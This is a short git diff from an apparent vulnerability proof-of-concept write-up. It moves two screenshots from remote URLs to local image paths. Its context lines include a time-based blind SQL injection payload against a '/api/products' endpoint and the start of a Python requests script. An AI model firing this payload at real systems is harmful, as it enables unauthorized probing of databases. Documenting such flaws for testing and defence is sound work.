@@ -15,9 +15,9 @@ icon_hash="-847565074"
 /api/products?limit=20&priceOrder=&salesOrder=&selectId=0*if(now()=sysdate(),sleep(6),0) 
 ```
 
-![image-20240616153608225](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406161536278.png)
+![image-20240616153608225](images/Y3c84202406161536278.png)
 
-![image-20240616153711514](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406161537576.png)
+![image-20240616153711514](images/lG4UI202406161537576.png)
 
 ```python
 import requests
